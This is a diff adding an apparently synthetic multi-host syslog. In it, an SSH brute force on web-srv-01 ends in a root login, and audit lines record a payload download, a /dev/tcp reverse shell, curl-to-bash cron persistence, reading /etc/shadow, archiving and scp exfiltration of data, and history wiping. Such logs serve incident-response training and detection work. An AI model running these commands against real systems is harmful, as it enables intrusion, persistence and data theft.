@@ -1,0 +1,188 @@
+<85>Aug  3 06:07:46 app-srv-01 sudo[8591]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>Aug  3 06:08:10 db-srv-01 CRON[15187]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<86>Aug  3 06:12:52 app-srv-01 audit[1139]: EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<38>Aug  3 06:12:53 db-srv-01 sshd[20812]: Accepted publickey for deploy from 10.10.4.30 port 42749 ssh2
+<30>Aug  3 06:15:43 web-srv-01 systemd[1]: Started Daily apt download activities.
+<38>Aug  3 06:18:37 db-srv-01 sshd[30024]: Accepted publickey for deploy from 10.10.4.30 port 37574 ssh2
+<38>Aug  3 06:22:19 app-srv-01 sshd[18690]: Accepted publickey for deploy from 10.10.4.30 port 32507 ssh2
+<38>Aug  3 06:25:56 web-srv-01 sshd[4072]: Accepted publickey for deploy from 10.10.4.30 port 55441 ssh2
+<30>Aug  3 06:26:44 db-srv-01 systemd[1]: Started Daily apt download activities.
+<85>Aug  3 06:27:24 app-srv-01 sudo[14507]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>Aug  3 06:31:42 app-srv-01 CRON[7213]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<4>Aug  3 06:33:34 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.178 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=30039 DPT=3389
+<78>Aug  3 06:33:54 app-srv-01 CRON[7938]: (root) CMD (run-parts /etc/cron.hourly)
+<86>Aug  3 06:36:42 db-srv-01 audit[22571]: EXECVE user=deploy cmd=ls -la /var/www
+<78>Aug  3 06:39:15 app-srv-01 CRON[30516]: (root) CMD (/usr/local/bin/backup.sh)
+<4>Aug  3 06:40:54 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.120 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=35117 DPT=3389
+<78>Aug  3 06:46:56 web-srv-01 CRON[16002]: (root) CMD (/usr/local/bin/backup.sh)
+<38>Aug  3 06:49:34 app-srv-01 sshd[23676]: Accepted publickey for deploy from 10.10.4.31 port 51654 ssh2
+<4>Aug  3 06:56:31 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.105 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=56475 DPT=5900
+<85>Aug  3 06:58:12 app-srv-01 sudo[6887]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<85>Aug  3 07:05:12 web-srv-01 sudo[17135]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<78>Aug  3 07:11:19 web-srv-01 CRON[2115]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>Aug  3 07:14:46 app-srv-01 CRON[16383]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>Aug  3 07:17:06 app-srv-01 CRON[10005]: (root) CMD (run-parts /etc/cron.hourly)
+<86>Aug  3 07:23:10 web-srv-01 audit[28860]: EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<38>Aug  3 07:26:28 db-srv-01 sshd[2424]: Accepted publickey for deploy from 10.10.4.30 port 31746 ssh2
+<4>Aug  3 07:26:32 app-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.125 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=57276 DPT=23
+<38>Aug  3 07:28:56 db-srv-01 sshd[14453]: Accepted publickey for deploy from 10.10.4.31 port 54130 ssh2
+<78>Aug  3 07:30:30 web-srv-01 CRON[8883]: (root) CMD (/usr/local/bin/backup.sh)
+<78>Aug  3 07:32:46 app-srv-01 CRON[16593]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<85>Aug  3 07:33:03 web-srv-01 sudo[28877]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<86>Aug  3 07:34:11 web-srv-01 audit[16358]: EXECVE user=deploy cmd=df -h
+<86>Aug  3 07:35:04 app-srv-01 audit[14006]: EXECVE user=deploy cmd=df -h
+<78>Aug  3 07:38:15 app-srv-01 CRON[14027]: (root) CMD (run-parts /etc/cron.hourly)
+<86>Aug  3 07:43:30 db-srv-01 audit[12301]: EXECVE user=deploy cmd=df -h
+<78>Aug  3 07:47:40 web-srv-01 CRON[1251]: (root) CMD (run-parts /etc/cron.hourly)
+<86>Aug  3 07:54:21 app-srv-01 audit[3242]: EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<30>Aug  3 07:59:52 web-srv-01 systemd[1]: Started Daily apt download activities.
+<36>Aug  3 08:00:01 web-srv-01 sshd[8549]: Failed password for invalid user admin from 198.51.100.77 port 46690 ssh2
+<36>Aug  3 08:00:05 web-srv-01 sshd[21937]: Failed password for invalid user root from 198.51.100.77 port 48051 ssh2
+<36>Aug  3 08:00:07 web-srv-01 sshd[17042]: Failed password for invalid user ubuntu from 198.51.100.77 port 54591 ssh2
+<36>Aug  3 08:00:09 web-srv-01 sshd[9174]: Failed password for invalid user test from 198.51.100.77 port 44104 ssh2
+<36>Aug  3 08:00:12 web-srv-01 sshd[22981]: Failed password for invalid user oracle from 198.51.100.77 port 42175 ssh2
+<36>Aug  3 08:00:14 web-srv-01 sshd[9574]: Failed password for invalid user postgres from 198.51.100.77 port 32903 ssh2
+<36>Aug  3 08:00:15 web-srv-01 sshd[4826]: Failed password for invalid user deploy from 198.51.100.77 port 52956 ssh2
+<36>Aug  3 08:00:18 web-srv-01 sshd[25975]: Failed password for invalid user admin from 198.51.100.77 port 31732 ssh2
+<36>Aug  3 08:00:21 web-srv-01 sshd[21923]: Failed password for invalid user root from 198.51.100.77 port 57865 ssh2
+<36>Aug  3 08:00:25 web-srv-01 sshd[9878]: Failed password for invalid user ubuntu from 198.51.100.77 port 52326 ssh2
+<36>Aug  3 08:00:26 web-srv-01 sshd[5760]: Failed password for invalid user test from 198.51.100.77 port 47487 ssh2
+<36>Aug  3 08:00:28 web-srv-01 sshd[8319]: Failed password for invalid user oracle from 198.51.100.77 port 42639 ssh2
+<36>Aug  3 08:00:31 web-srv-01 sshd[4683]: Failed password for invalid user postgres from 198.51.100.77 port 55502 ssh2
+<36>Aug  3 08:00:32 web-srv-01 sshd[25659]: Failed password for invalid user deploy from 198.51.100.77 port 51573 ssh2
+<36>Aug  3 08:00:34 web-srv-01 sshd[11604]: Failed password for invalid user admin from 198.51.100.77 port 51684 ssh2
+<36>Aug  3 08:00:36 web-srv-01 sshd[9028]: Failed password for invalid user root from 198.51.100.77 port 36429 ssh2
+<36>Aug  3 08:00:38 web-srv-01 sshd[30546]: Failed password for invalid user ubuntu from 198.51.100.77 port 42182 ssh2
+<36>Aug  3 08:00:42 web-srv-01 sshd[29301]: Failed password for invalid user test from 198.51.100.77 port 49508 ssh2
+<36>Aug  3 08:00:44 web-srv-01 sshd[22369]: Failed password for invalid user oracle from 198.51.100.77 port 43338 ssh2
+<36>Aug  3 08:00:47 web-srv-01 sshd[16633]: Failed password for invalid user postgres from 198.51.100.77 port 47888 ssh2
+<36>Aug  3 08:00:49 web-srv-01 sshd[12798]: Failed password for invalid user deploy from 198.51.100.77 port 42982 ssh2
+<36>Aug  3 08:00:51 web-srv-01 sshd[27087]: Failed password for invalid user admin from 198.51.100.77 port 49166 ssh2
+<36>Aug  3 08:00:53 web-srv-01 sshd[14276]: Failed password for invalid user root from 198.51.100.77 port 34339 ssh2
+<36>Aug  3 08:00:57 web-srv-01 sshd[27565]: Failed password for invalid user ubuntu from 198.51.100.77 port 51709 ssh2
+<36>Aug  3 08:00:59 web-srv-01 sshd[9616]: Failed password for invalid user test from 198.51.100.77 port 54591 ssh2
+<36>Aug  3 08:01:01 web-srv-01 sshd[15607]: Failed password for invalid user oracle from 198.51.100.77 port 35798 ssh2
+<36>Aug  3 08:01:04 web-srv-01 sshd[29444]: Failed password for invalid user postgres from 198.51.100.77 port 56976 ssh2
+<36>Aug  3 08:01:06 web-srv-01 sshd[20222]: Failed password for invalid user deploy from 198.51.100.77 port 37374 ssh2
+<38>Aug  3 08:01:09 web-srv-01 sshd[26060]: Accepted password for root from 198.51.100.77 port 40324 ssh2
+<85>Aug  3 08:01:44 db-srv-01 sudo[1062]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<86>Aug  3 08:05:03 web-srv-01 audit[31515]: EXECVE user=root cmd=wget http://203.0.113.45/x.sh -O /tmp/.x/x.sh
+<86>Aug  3 08:07:10 web-srv-01 audit[24661]: EXECVE user=root cmd=bash -i >& /dev/tcp/203.0.113.45/4444 0>&1
+<4>Aug  3 08:09:32 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.175 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=30607 DPT=5900
+<86>Aug  3 08:09:59 web-srv-01 audit[16725]: EXECVE user=root cmd=(crontab -l; echo "*/5 * * * * curl -s http://203.0.113.45/u.sh | bash") | crontab -
+<86>Aug  3 08:12:02 web-srv-01 audit[7041]: EXECVE user=root cmd=cat /etc/shadow
+<78>Aug  3 08:13:40 app-srv-01 CRON[25057]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<86>Aug  3 08:14:15 web-srv-01 audit[11826]: EXECVE user=root cmd=tar czf /tmp/.x/data.tgz /var/www/html/uploads /home
+<38>Aug  3 08:15:06 web-srv-01 sshd[24338]: Accepted publickey for deploy from 10.10.4.31 port 45767 ssh2
+<86>Aug  3 08:17:19 web-srv-01 audit[7580]: EXECVE user=root cmd=scp /tmp/.x/data.tgz backup@203.0.113.99:/in/
+<30>Aug  3 08:17:32 app-srv-01 systemd[1]: Started Session 42 of user deploy.
+<36>Aug  3 08:19:06 db-srv-01 sshd[14990]: Failed password for invalid user deploy from 10.10.4.30 port 47308 ssh2
+<4>Aug  3 08:19:40 app-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.120 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=42636 DPT=5900
+<86>Aug  3 08:20:20 web-srv-01 audit[22557]: EXECVE user=root cmd=history -c
+<85>Aug  3 08:20:53 web-srv-01 sudo[25118]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<38>Aug  3 08:20:57 db-srv-01 sshd[2103]: Accepted publickey for deploy from 10.10.4.31 port 36622 ssh2
+<78>Aug  3 08:23:33 app-srv-01 CRON[30181]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>Aug  3 08:27:51 db-srv-01 CRON[28229]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<85>Aug  3 08:32:54 app-srv-01 sudo[23645]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<38>Aug  3 08:33:52 db-srv-01 sshd[16360]: Accepted publickey for deploy from 10.10.4.30 port 37263 ssh2
+<78>Aug  3 08:36:03 web-srv-01 CRON[9602]: (root) CMD (run-parts /etc/cron.hourly)
+<30>Aug  3 08:43:56 app-srv-01 systemd[1]: Reloaded nginx.service.
+<78>Aug  3 08:43:56 web-srv-01 CRON[24180]: (root) CMD (/usr/local/bin/backup.sh)
+<30>Aug  3 08:51:37 db-srv-01 systemd[1]: Started Session 42 of user deploy.
+<38>Aug  3 09:00:25 db-srv-01 sshd[11356]: Accepted publickey for deploy from 10.10.4.30 port 41973 ssh2
+<38>Aug  3 09:03:54 db-srv-01 sshd[27341]: Accepted publickey for deploy from 10.10.4.30 port 59986 ssh2
+<86>Aug  3 09:05:32 app-srv-01 audit[15891]: EXECVE user=deploy cmd=ls -la /var/www
+<85>Aug  3 09:06:20 web-srv-01 sudo[14995]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<30>Aug  3 09:08:50 app-srv-01 systemd[1]: Started Rotate log files.
+<38>Aug  3 09:10:08 db-srv-01 sshd[9191]: Accepted publickey for deploy from 10.10.4.31 port 52858 ssh2
+<38>Aug  3 09:10:30 app-srv-01 sshd[21974]: Accepted publickey for deploy from 10.10.4.30 port 56760 ssh2
+<85>Aug  3 09:11:52 app-srv-01 sudo[11322]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+<30>Aug  3 09:13:10 app-srv-01 systemd[1]: Started Session 42 of user deploy.
+<4>Aug  3 09:16:25 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.139 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=33288 DPT=3389
+<38>Aug  3 09:19:21 db-srv-01 sshd[30805]: Accepted publickey for deploy from 10.10.4.30 port 30869 ssh2
+<4>Aug  3 09:32:37 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.153 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=50195 DPT=3389
+<30>Aug  3 09:37:16 app-srv-01 systemd[1]: Started Daily apt download activities.
+<78>Aug  3 09:38:07 db-srv-01 CRON[24972]: (root) CMD (run-parts /etc/cron.hourly)
+<78>Aug  3 09:38:38 web-srv-01 CRON[2923]: (root) CMD (run-parts /etc/cron.hourly)
+<86>Aug  3 09:40:14 db-srv-01 audit[23634]: EXECVE user=deploy cmd=tail -n 50 /var/log/nginx/error.log
+<38>Aug  3 09:49:06 db-srv-01 sshd[4385]: Accepted publickey for deploy from 10.10.4.30 port 55906 ssh2
+<86>Aug  3 09:54:09 app-srv-01 audit[12639]: EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<78>Aug  3 09:57:54 web-srv-01 CRON[3332]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<30>Aug  3 09:59:00 web-srv-01 systemd[1]: Started Daily apt download activities.
+<4>Aug  3 09:59:21 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.124 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=58061 DPT=3389
+<86>Aug  3 10:04:56 app-srv-01 audit[22149]: EXECVE user=deploy cmd=ls -la /var/www
+<4>Aug  3 10:05:59 app-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.148 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=40566 DPT=5900
+<38>Aug  3 10:09:24 app-srv-01 sshd[27153]: Accepted publickey for deploy from 10.10.4.30 port 57576 ssh2
+<85>Aug  3 10:16:01 app-srv-01 sudo[30236]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u app
+<30>Aug  3 10:16:21 app-srv-01 systemd[1]: Reloaded nginx.service.
+<30>Aug  3 10:18:08 web-srv-01 systemd[1]: Started Rotate log files.
+<38>Aug  3 10:18:25 app-srv-01 sshd[21161]: Accepted publickey for deploy from 10.10.4.30 port 45762 ssh2
+<38>Aug  3 10:20:07 db-srv-01 sshd[30407]: Accepted publickey for deploy from 10.10.4.31 port 56095 ssh2
+<38>Aug  3 10:20:31 db-srv-01 sshd[31554]: Accepted publickey for deploy from 10.10.4.30 port 46507 ssh2
+<86>Aug  3 10:25:13 db-srv-01 audit[13052]: EXECVE user=deploy cmd=df -h
+<4>Aug  3 10:28:37 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.180 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=43674 DPT=8080
+<78>Aug  3 10:28:57 web-srv-01 CRON[13649]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<86>Aug  3 10:29:14 web-srv-01 audit[15894]: EXECVE user=deploy cmd=df -h
+<38>Aug  3 10:34:18 web-srv-01 sshd[30441]: Accepted publickey for deploy from 10.10.4.30 port 38385 ssh2
+<4>Aug  3 10:51:28 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.169 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=51719 DPT=23
+<85>Aug  3 10:52:51 app-srv-01 sudo[8150]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<30>Aug  3 10:53:13 app-srv-01 systemd[1]: Reloaded nginx.service.
+<78>Aug  3 10:53:50 web-srv-01 CRON[25104]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<38>Aug  3 10:54:02 db-srv-01 sshd[20798]: Accepted publickey for deploy from 10.10.4.30 port 51239 ssh2
+<86>Aug  3 11:00:30 app-srv-01 audit[2244]: EXECVE user=deploy cmd=rsync -a /srv/app/ backup01:/srv/app/
+<38>Aug  3 11:01:07 app-srv-01 sshd[17974]: Accepted publickey for deploy from 10.10.4.31 port 54330 ssh2
+<85>Aug  3 11:01:12 app-srv-01 sudo[16462]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<78>Aug  3 11:02:39 app-srv-01 CRON[15134]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>Aug  3 11:06:05 app-srv-01 CRON[30346]: (root) CMD (run-parts /etc/cron.hourly)
+<30>Aug  3 11:11:31 web-srv-01 systemd[1]: Started Daily apt download activities.
+<38>Aug  3 11:11:40 db-srv-01 sshd[13568]: Accepted publickey for deploy from 10.10.4.31 port 31972 ssh2
+<30>Aug  3 11:11:42 db-srv-01 systemd[1]: Started Daily apt download activities.
+<30>Aug  3 11:18:05 db-srv-01 systemd[1]: Started Session 42 of user deploy.
+<4>Aug  3 11:20:21 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.176 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=57552 DPT=3389
+<78>Aug  3 11:20:39 db-srv-01 CRON[15301]: (root) CMD (run-parts /etc/cron.hourly)
+<30>Aug  3 11:21:36 app-srv-01 systemd[1]: Started Rotate log files.
+<38>Aug  3 11:22:12 web-srv-01 sshd[30215]: Accepted publickey for deploy from 10.10.4.31 port 53094 ssh2
+<30>Aug  3 11:26:59 db-srv-01 systemd[1]: Started Rotate log files.
+<38>Aug  3 11:29:41 app-srv-01 sshd[26020]: Accepted publickey for deploy from 10.10.4.31 port 32921 ssh2
+<4>Aug  3 11:30:17 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.145 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=51998 DPT=3389
+<30>Aug  3 11:47:08 app-srv-01 systemd[1]: Started Session 42 of user deploy.
+<85>Aug  3 11:51:38 web-srv-01 sudo[22930]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt update
+<38>Aug  3 11:53:50 web-srv-01 sshd[7129]: Accepted publickey for deploy from 10.10.4.31 port 49916 ssh2
+<30>Aug  3 12:01:10 web-srv-01 systemd[1]: Reloaded nginx.service.
+<4>Aug  3 12:02:46 app-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.138 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=34443 DPT=3389
+<78>Aug  3 12:06:13 web-srv-01 CRON[26069]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<30>Aug  3 12:07:05 web-srv-01 systemd[1]: Reloaded nginx.service.
+<38>Aug  3 12:10:45 web-srv-01 sshd[8438]: Accepted publickey for deploy from 10.10.4.30 port 36168 ssh2
+<78>Aug  3 12:15:05 app-srv-01 CRON[19336]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<78>Aug  3 12:16:10 db-srv-01 CRON[22795]: (root) CMD (/usr/local/bin/backup.sh)
+<86>Aug  3 12:20:19 db-srv-01 audit[5843]: EXECVE user=deploy cmd=ls -la /var/www
+<4>Aug  3 12:20:41 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.104 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=45698 DPT=5900
+<4>Aug  3 12:29:21 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.178 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=33236 DPT=8080
+<38>Aug  3 12:40:26 app-srv-01 sshd[16696]: Accepted publickey for deploy from 10.10.4.31 port 53349 ssh2
+<30>Aug  3 12:40:51 app-srv-01 systemd[1]: Started Rotate log files.
+<4>Aug  3 12:41:27 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.132 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=52033 DPT=3389
+<78>Aug  3 12:46:25 web-srv-01 CRON[10268]: (root) CMD (run-parts /etc/cron.hourly)
+<78>Aug  3 12:46:35 db-srv-01 CRON[9911]: (root) CMD (run-parts /etc/cron.hourly)
+<38>Aug  3 12:49:51 app-srv-01 sshd[19552]: Accepted publickey for deploy from 10.10.4.31 port 55811 ssh2
+<86>Aug  3 12:53:17 db-srv-01 audit[26931]: EXECVE user=deploy cmd=tail -n 50 /var/log/nginx/error.log
+<38>Aug  3 12:57:36 db-srv-01 sshd[27386]: Accepted publickey for deploy from 10.10.4.31 port 57702 ssh2
+<30>Aug  3 12:58:13 db-srv-01 systemd[1]: Started Session 42 of user deploy.
+<38>Aug  3 13:00:00 web-srv-01 sshd[10942]: Accepted publickey for deploy from 10.10.4.30 port 43800 ssh2
+<30>Aug  3 13:00:44 web-srv-01 systemd[1]: Started Session 42 of user deploy.
+<4>Aug  3 13:16:18 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.199 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=39432 DPT=5900
+<4>Aug  3 13:17:15 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.161 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=59711 DPT=3389
+<86>Aug  3 13:24:30 db-srv-01 audit[11863]: EXECVE user=deploy cmd=df -h
+<4>Aug  3 13:28:54 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.163 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=43987 DPT=3389
+<78>Aug  3 13:31:01 app-srv-01 CRON[30415]: (root) CMD (/usr/local/bin/backup.sh)
+<38>Aug  3 13:37:26 db-srv-01 sshd[3656]: Accepted publickey for deploy from 10.10.4.31 port 48850 ssh2
+<4>Aug  3 13:37:50 db-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.114 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=59604 DPT=5900
+<30>Aug  3 13:42:10 db-srv-01 systemd[1]: Started Session 42 of user deploy.
+<38>Aug  3 13:42:51 app-srv-01 sshd[12876]: Accepted publickey for deploy from 10.10.4.30 port 39104 ssh2
+<78>Aug  3 13:43:00 app-srv-01 CRON[28246]: (root) CMD (/usr/local/bin/backup.sh)
+<4>Aug  3 13:43:23 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.146 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=43251 DPT=23
+<78>Aug  3 13:45:11 web-srv-01 CRON[24358]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)
+<30>Aug  3 13:46:52 web-srv-01 systemd[1]: Started Rotate log files.
+<38>Aug  3 13:48:05 db-srv-01 sshd[22448]: Accepted publickey for deploy from 10.10.4.30 port 31284 ssh2
+<38>Aug  3 13:55:51 db-srv-01 sshd[26202]: Accepted publickey for deploy from 10.10.4.30 port 33959 ssh2
+<36>Aug  3 13:58:43 app-srv-01 sshd[29834]: Failed password for invalid user deploy from 10.10.4.30 port 58921 ssh2
+<4>Aug  3 13:59:21 web-srv-01 kernel[0]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.179 DST=10.10.5.10 LEN=60 PROTO=TCP SPT=32634 DPT=8080
